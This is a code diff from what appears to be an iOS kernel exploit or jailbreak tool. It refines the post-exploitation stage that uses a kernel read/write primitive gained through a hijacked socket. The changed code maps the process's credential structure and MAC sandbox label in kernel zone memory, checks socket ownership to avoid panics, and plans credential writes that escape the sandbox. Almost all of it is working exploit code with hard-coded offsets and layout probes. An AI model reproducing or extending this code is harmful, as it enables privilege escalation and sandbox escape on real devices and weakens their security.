@@ -517,6 +517,10 @@ extern int csops(pid_t pid, unsigned int ops, void *usraddr, size_t usrsz);
 #define PROC_ACCESS_SPAN           0x1000
 #define PROC_RO_ACCESS_SPAN        0x80
 
+static void dump_credential_map(uint64_t cred, uint64_t label, char *report,
+                                size_t report_size);
+static void persist_report(char *report, size_t report_size);
+
 static uint64_t g_krw_socket_kaddr = 0;
 static uint64_t g_krw_pcb_kaddr = 0;
 static uint64_t g_self_ucred = 0;
@@ -530,6 +534,7 @@ static int g_label_embedded = 0;
 // no label byte may be written: both fixed builds still panicked because the
 // write was planned from an assumed layout instead of a measured one.
 static int g_label_proven = 0;
+static int g_socket_is_self = 0;
 static size_t g_cred_obj_span = UCRED_SIZE;  // discovered credential element
 static int g_label_slot_used = -1;
 static uint64_t g_self_proc = 0;
@@ -577,6 +582,13 @@ static uint32_t read_le32(const uint8_t *p)
     return value;
 }
 
+static uint64_t read_le64(const uint8_t *p)
+{
+    uint64_t v = 0;
+    memcpy(&v, p, sizeof(v));
+    return v;
+}
+
 static int is_kernel_pointer(uint64_t value)
 {
     return (value & 0xffff000000000000ULL) == 0xffff000000000000ULL;
@@ -602,6 +614,7 @@ void sword_support_set_krw_socket_pair(uint64_t socket_kaddr, uint64_t pcb_kaddr
         g_label_extent = 0;
         g_label_embedded = 0;
         g_label_proven = 0;
+        g_socket_is_self = 0;
         g_label_slot_used = -1;
         g_cred_obj_span = UCRED_SIZE;
         g_self_proc = 0;
@@ -792,37 +805,45 @@ static int mac_label_slot_valid(int slot)
 #define SWORD_PAGE_MASK 0x3fffULL  /* 16 KB zone pages on every supported device */
 #endif
 
-// `label_off` is the offset of the label *storage* inside a credential; the
-// pointer that refers to it sits 8 bytes earlier, so that is the field compared
-// here. Returns the stride of the next credential that shows the same pattern.
-static int discover_cred_element_size(uint64_t cred, size_t label_off,
-                                      size_t *stride_out)
+// Every access through the ICMP6 transport is a full 32-byte window, and the
+// kernel validates that window against the zone element containing it (that is
+// what four "zone bound checks ... in zone [cred]" panics on this device have
+// been: a 32-byte window planted at <cred element>+0x80, 16 bytes past the end of
+// a 144-byte element). So a probe may only read spans that lie inside one element.
+//
+// Two such reads settle the credential layout:
+//
+//   A. the word at cred+0x78 - if it equals cred+0x80 the label is embedded in
+//      this credential's tail, exactly as the element size implies;
+//   B. the word at cred+0x108 - the same field of the element that starts at
+//      cred+0x90; if it equals cred+0x110 the stride really is 0x90 and the
+//      embedded pattern repeats, so 0x90 is measured, not assumed.
+//
+// Read A uses [cred, cred+0x90) (its last window is anchored to end at cred+0x90)
+// and read B uses [cred+0x90, cred+0x120); neither can cross an element boundary.
+#define CRED_ELEMENT_SIZE  0x90
+#define CRED_LABEL_OFF     UCRED_OFF_LABEL
+
+static int cred_element_probe(uint64_t cred, uint64_t *self_word,
+                              uint64_t *neighbour_word)
 {
-    if (label_off < sizeof(uint64_t)) {
-        return 0;
+    uint8_t own[CRED_ELEMENT_SIZE];
+    uint8_t next[0x30];
+    if (sword_kread_bounded(cred, own, sizeof(own), cred,
+                            sizeof(own)) != 0) {
+        return -1;
     }
-    size_t ptr_off = label_off - sizeof(uint64_t);
-    uint64_t page_end = (cred | (uint64_t)SWORD_PAGE_MASK) + 1;
-    for (size_t stride = 0x40; stride <= 0x200; stride += 8) {
-        uint64_t next = cred + stride;
-        if (next + label_off + sizeof(uint64_t) > page_end) {
-            break;  /* stay inside the mapped zone page */
-        }
-        if (next <= cred) {
-            continue;
-        }
-        uint64_t self = 0;
-        if (sword_read64_obj(next + ptr_off, &self, cred,
-                             stride + label_off + sizeof(uint64_t) - cred) != 0) {
-            continue;
-        }
-        self = UNSIGN_PTR(self);
-        if (self == next + label_off) {
-            *stride_out = stride;
-            return 1;
-        }
+    memcpy(self_word, own + CRED_LABEL_OFF, sizeof(*self_word));
+    *self_word = UNSIGN_PTR(*self_word);
+    if (sword_kread_bounded(cred + CRED_ELEMENT_SIZE, next, sizeof(next),
+                            cred + CRED_ELEMENT_SIZE, sizeof(next)) != 0) {
+        return 0;  /* the neighbour may belong to a different generation; A alone
+                      still decides whether the label is embedded */
     }
-    return 0;
+    memcpy(neighbour_word, next + (CRED_ELEMENT_SIZE + CRED_LABEL_OFF) -
+                              CRED_ELEMENT_SIZE, sizeof(*neighbour_word));
+    *neighbour_word = UNSIGN_PTR(*neighbour_word);
+    return 1;
 }
 
 // Work out the label geometry from the credential and the pointer stored in it.
@@ -833,47 +854,44 @@ static void resolve_label_geometry(uint64_t cred, uint64_t label,
                                    char *report, size_t report_size)
 {
     g_label_proven = 0;
-    g_label_embedded = (label > cred) && (label - cred < MAC_LABEL_EMBEDDED_LIMIT);
-    if (g_label_embedded) {
-        size_t stride = 0;
+    uint64_t self_word = 0, neighbour_word = 0;
+    int probed = cred_element_probe(cred, &self_word, &neighbour_word);
+    int embedded = probed >= 0 && self_word == cred + CRED_LABEL_OFF + sizeof(uint64_t);
+    int stride_confirmed = probed == 1 &&
+        neighbour_word == cred + CRED_ELEMENT_SIZE + CRED_LABEL_OFF + sizeof(uint64_t);
+    g_label_embedded = embedded;
+    if (embedded) {
         g_label_owner = cred;
-        g_label_owner_size = (label - cred) + MAC_LABEL_EMBEDDED_SIZE;
-        g_label_extent = MAC_LABEL_EMBEDDED_SIZE;
-        if (discover_cred_element_size(cred, label - cred, &stride) &&
-            stride >= (label - cred) + sizeof(uint64_t)) {
-            // A second credential shows the same tail pattern exactly `stride`
-            // away, so the zone element is that big: every later write can be
-            // bounded by something the kernel itself confirms.
-            g_label_owner_size = stride;
-            g_label_extent = stride - (label - cred);
-            g_label_proven = 1;
-            report_append(report, report_size,
-                          "label storage embedded at cred+%#llx, next credential "
-                          "at +%#llx: element size proven, label extent %#llx.\n",
-                          (unsigned long long)(label - cred),
-                          (unsigned long long)stride,
-                          (unsigned long long)g_label_extent);
-        } else {
-            report_append(report, report_size,
-                          "label storage looks embedded at cred+%#llx but no "
-                          "second credential confirms the element size: the label "
-                          "will not be written.\n",
-                          (unsigned long long)(label - cred));
-        }
+        g_label_owner_size = CRED_ELEMENT_SIZE;
+        g_label_extent = CRED_ELEMENT_SIZE - CRED_LABEL_OFF - sizeof(uint64_t);
+        g_label_proven = 1;
+        report_append(report, report_size,
+                      "label embedded: *(cred+%#llx) == cred+%#llx%s, element %s at "
+                      "%#llx, label extent %#llx -> slot 0 writable at cred+%#llx.\n",
+                      (unsigned long long)CRED_LABEL_OFF,
+                      (unsigned long long)(CRED_LABEL_OFF + sizeof(uint64_t)),
+                      stride_confirmed ? " and the next credential repeats the pattern" : "",
+                      stride_confirmed ? "size measured" : "size from the panic logs",
+                      (unsigned long long)CRED_ELEMENT_SIZE,
+                      (unsigned long long)g_label_extent,
+                      (unsigned long long)(CRED_LABEL_OFF + 2 * sizeof(uint64_t)));
     } else {
-        // The label is not inside the credential we located. The two device
-        // panics both wrote a 32-byte window starting at exactly
-        // <cred element>+0x80, which is what this branch produced, so it is now
-        // read-only until the map below explains the real layout.
+        // Either the field at +0x78 is not cr_label on this build, or the pointer
+        // there belongs to a different credential. Both fixed builds wrote a
+        // 32-byte window starting at <some cred>+0x80 from this state, so nothing
+        // in the label region may be touched until the map explains it.
         g_label_owner = label;
         g_label_owner_size = MAC_LABEL_OBJECT_SIZE;
-        g_label_extent = MAC_LABEL_OBJECT_SIZE;
+        g_label_extent = 0;   /* no slot is reachable */
         report_append(report, report_size,
-                      "label %#llx is %#llx bytes away from the credential at "
-                      "%#llx, outside its tail: geometry UNPROVEN, the label will "
-                      "not be written.\n", (unsigned long long)label,
-                      (unsigned long long)(label - cred),
-                      (unsigned long long)cred);
+                      "cr_label not confirmed: *(cred+%#llx) = %#llx, expected %#llx "
+                      "(label read from the exploit = %#llx, %#llx from cred). "
+                      "The label will not be written.\n",
+                      (unsigned long long)CRED_LABEL_OFF,
+                      (unsigned long long)self_word,
+                      (unsigned long long)(cred + CRED_LABEL_OFF + sizeof(uint64_t)),
+                      (unsigned long long)label,
+                      (unsigned long long)(label - cred));
     }
     g_cred_obj_span = g_label_embedded ? g_label_owner_size : UCRED_SIZE;
     g_label_slot_used = -1;
@@ -1227,6 +1245,35 @@ static int locate_self_credential(uint64_t *ucred_out, uint64_t *label_out,
 
     g_self_ucred = found_ucred;
     g_self_label = found_label;
+
+    // uid and gid match is not proof of ownership: every user app on the device
+    // runs with the same uid/gid, and the KRW socket is chosen from the inpcb
+    // list rather than from this process's own fd table, so its so_cred can
+    // legitimately belong to another process. so_last_pid is the field that says
+    // whose syscall last used this socket, and the validated proc chain is the
+    // other proof; without one of them a credential write is a write into someone
+    // else's task.
+    uint32_t sock_pid = 0;
+    sword_read32_obj(g_krw_socket_kaddr + g_offsets.socket_last_pid, &sock_pid,
+                     g_krw_socket_kaddr, SOCKET_SCAN_SPAN);
+    g_socket_is_self = (sock_pid == (uint32_t)getpid());
+    report_append(report, report_size,
+                  "socket+%#llx so_last_pid = %u, this process = %u, proc chain "
+                  "validated = %s -> credential is %s.\n",
+                  (unsigned long long)g_offsets.socket_last_pid,
+                  (unsigned)sock_pid, (unsigned)getpid(),
+                  g_runtime.proc_found ? "yes" : "no",
+                  (g_socket_is_self || g_runtime.proc_found) ? "ours"
+                                                             : "UNOWNED, writes refused");
+    if (!g_socket_is_self && !g_runtime.proc_found) {
+        resolve_label_geometry(found_ucred, found_label, report, report_size);
+        dump_credential_map(found_ucred, found_label, report, report_size);
+        persist_report(report, report_size);
+        g_self_ucred = 0;
+        g_self_label = 0;
+        return -1;
+    }
+
     resolve_label_geometry(found_ucred, found_label, report, report_size);
     if (ucred_out) *ucred_out = found_ucred;
     if (label_out) *label_out = found_label;
@@ -1300,7 +1347,7 @@ static int have_current_cs_platform_binary(void)
 // Bumped whenever the escape logic changes, and printed at the top of every
 // post-KRW report and into the on-disk escape log. A panic log alone cannot say
 // which build produced it; this string can.
-#define SWORDLAB_ESCAPE_BUILD "labelmap-3"
+#define SWORDLAB_ESCAPE_BUILD "safemap-5"
 
 // Which revision of the escape logic this binary contains. Printed at the head of
 // every report and shown by the app as soon as a module is loaded, because a
@@ -1346,9 +1393,6 @@ static void persist_report(char *report, size_t report_size)
     (void)report_size;
 #endif
 }
-
-static void dump_credential_map(uint64_t cred, uint64_t label, char *report,
-                                size_t report_size);
 
 int sword_post_inspect_self(char *report, size_t report_size)
 {
@@ -1497,66 +1541,86 @@ static int write_self_credentials(char *report, size_t report_size)
     return 0;
 }
 
-// Read-only map of the credential and everything its words point at. Two device
-// panics showed a 32-byte window starting at <cred element>+0x80, which no
-// assumption in this file predicts, so the layout is now measured and reported
-// instead of argued about. Nothing here writes, and every address visited is
-// either inside the page holding our own credential or a value that already
-// passed is_kernel_pointer(), which is what the exploit walks anyway.
-#define CRED_MAP_BACK  0x20
-#define CRED_MAP_FORWARD 0x140
-
+// Read-only map of this process's credential.
+//
+// It deliberately follows no pointers. The previous revision read 16 bytes at
+// every kernel-pointer-looking word, but a read through this transport is still a
+// 32-byte window, and reading a credential's own label word therefore planted a
+// window at <cred element>+0x80 - the exact access that has now panicked four
+// times. Everything below is read from spans that provably lie inside one zone
+// element, and the whole map is produced from three reads.
 static void dump_credential_map(uint64_t cred, uint64_t label, char *report,
                                 size_t report_size)
 {
-    uint64_t base = cred - CRED_MAP_BACK;
-    size_t span = CRED_MAP_BACK + CRED_MAP_FORWARD;
+    uint8_t before[0x20];
+    uint8_t own[CRED_ELEMENT_SIZE];
+    uint8_t after[0x30];
+    int have_before = sword_kread_bounded(cred - sizeof(before), before,
+                                          sizeof(before), cred - sizeof(before),
+                                          sizeof(before)) == 0;
+    int have_own = sword_kread_bounded(cred, own, sizeof(own), cred,
+                                       sizeof(own)) == 0;
+    int have_after = sword_kread_bounded(cred + CRED_ELEMENT_SIZE, after,
+                                         sizeof(after), cred + CRED_ELEMENT_SIZE,
+                                         sizeof(after)) == 0;
 
     report_append(report, report_size,
-                  "--- credential map: %#llx .. %#llx (read only) ---\n",
-                  (unsigned long long)base, (unsigned long long)(base + span));
-    for (size_t off = 0; off + sizeof(uint64_t) <= span; off += sizeof(uint64_t)) {
-        uint64_t where = base + off;
-        uint64_t value = 0;
-        if (sword_read64_obj(where, &value, base, span) != 0) {
-            report_append(report, report_size, "%+#llx: unreadable\n",
-                          (unsigned long long)((int64_t)off - (int64_t)CRED_MAP_BACK));
-            continue;
-        }
-        value = UNSIGN_PTR(value);
-        int64_t rel = (int64_t)off - (int64_t)CRED_MAP_BACK;
-        if (value >= base && value < base + span) {
-            report_append(report, report_size,
-                          "%+#llx: %#llx  -> inside this credential at %+lld\n",
-                          rel, (unsigned long long)value,
-                          (int64_t)value - (int64_t)cred);
-        } else if (is_kernel_pointer(value)) {
-            uint64_t w0 = 0, w1 = 0;
-            int got = sword_read64_obj(value, &w0, value,
-                                       2 * sizeof(uint64_t)) == 0;
-            sword_read64_obj(value + sizeof(uint64_t), &w1, value,
-                             2 * sizeof(uint64_t));
-            report_append(report, report_size,
-                          "%+#llx: %#llx  -> kernel obj [%#llx, %#llx]%s\n", rel,
-                          (unsigned long long)value, (unsigned long long)w0,
-                          (unsigned long long)w1, got ? "" : " (unreadable)");
-        } else {
-            report_append(report, report_size, "%+#llx: %#llx\n", rel,
-                          (unsigned long long)value);
-        }
-        if (where == cred + UCRED_OFF_LABEL) {
-            report_append(report, report_size,
-                          "      (this is the field used as cr_label; the resolved "
-                          "label is %#llx)\n", (unsigned long long)label);
+                  "--- credential map %#llx (three bounded reads: [%#llx,%#llx), "
+                  "[%#llx,%#llx), [%#llx,%#llx)) ---\n",
+                  (unsigned long long)cred,
+                  (unsigned long long)(cred - sizeof(before)),
+                  (unsigned long long)cred, (unsigned long long)cred,
+                  (unsigned long long)(cred + sizeof(own)),
+                  (unsigned long long)(cred + CRED_ELEMENT_SIZE),
+                  (unsigned long long)(cred + CRED_ELEMENT_SIZE + sizeof(after)));
+
+    if (have_before) {
+        for (size_t off = 0; off + 8 <= sizeof(before); off += 8) {
+            uint64_t v = UNSIGN_PTR(read_le64(before + off));
+            report_append(report, report_size, "%+lld: %#llx\n",
+                          (int64_t)off - (int64_t)sizeof(before),
+                          (unsigned long long)v);
         }
     }
-    if (label >= base && label < base + span) {
+    if (!have_own) {
+        report_append(report, report_size, "credential read failed.\n");
+    } else {
+        for (size_t off = 0; off + 8 <= sizeof(own); off += 8) {
+            uint64_t v = UNSIGN_PTR(read_le64(own + off));
+            const char *note = "";
+            if (off == CRED_LABEL_OFF && v == cred + off + 8) {
+                note = "   <- cr_label: embedded mac_label";
+            } else if (off == UCRED_OFF_UID || off == UCRED_OFF_RUID ||
+                       off == UCRED_OFF_SVUID) {
+                note = "   <- uid field group";
+            } else if (off == UCRED_OFF_RGID || off == UCRED_OFF_SVGID) {
+                note = "   <- gid field group";
+            }
+            report_append(report, report_size, "%+04zu: %#llx%s\n", off,
+                          (unsigned long long)v, note);
+        }
+    }
+    if (have_after) {
+        for (size_t off = 0; off + 8 <= sizeof(after); off += 8) {
+            uint64_t v = UNSIGN_PTR(read_le64(after + off));
+            const char *note = "";
+            if (CRED_ELEMENT_SIZE + off == CRED_LABEL_OFF + CRED_ELEMENT_SIZE - 8 &&
+                v == cred + CRED_ELEMENT_SIZE + CRED_LABEL_OFF + 8) {
+                note = "   <- neighbour cr_label: stride 0x90 confirmed";
+            }
+            report_append(report, report_size, "+%04zu: %#llx%s\n",
+                          CRED_ELEMENT_SIZE + off, (unsigned long long)v, note);
+        }
+    } else {
         report_append(report, report_size,
-                      "label sits inside the credential at %+lld, leaving %lu bytes "
-                      "before the mapped window ends.\n",
-                      (int64_t)label - (int64_t)cred,
-                      (unsigned long)(base + span - label));
+                      "element at +%#llx unreadable: stride not confirmed from the "
+                      "neighbour.\n", (unsigned long long)CRED_ELEMENT_SIZE);
     }
+    report_append(report, report_size,
+                  "cr_label read by the exploit = %#llx; expected for an embedded "
+                  "label = %#llx; geometry %s.\n", (unsigned long long)label,
+                  (unsigned long long)(cred + CRED_LABEL_OFF + sizeof(uint64_t)),
+                  g_label_proven ? "PROVEN (slot 0 writable)" : "UNPROVEN (no label write)");
     report_append(report, report_size, "--- end map ---\n");
 }
 
@@ -1840,6 +1904,12 @@ int sword_post_unsandbox_self(char *report, size_t report_size)
     // Written before any mutation: if the next stage panics, this is the state
     // the device was left in.
     persist_report(report, report_size);
+
+    if (!g_self_ucred) {
+        report_append(report, report_size,
+                      "Credential ownership unproven; no write attempted.\n");
+        return -3;
+    }
 
     if (write_self_credentials(report, report_size) != 0) {
         report_append(report, report_size, "Restoring credential.\n");
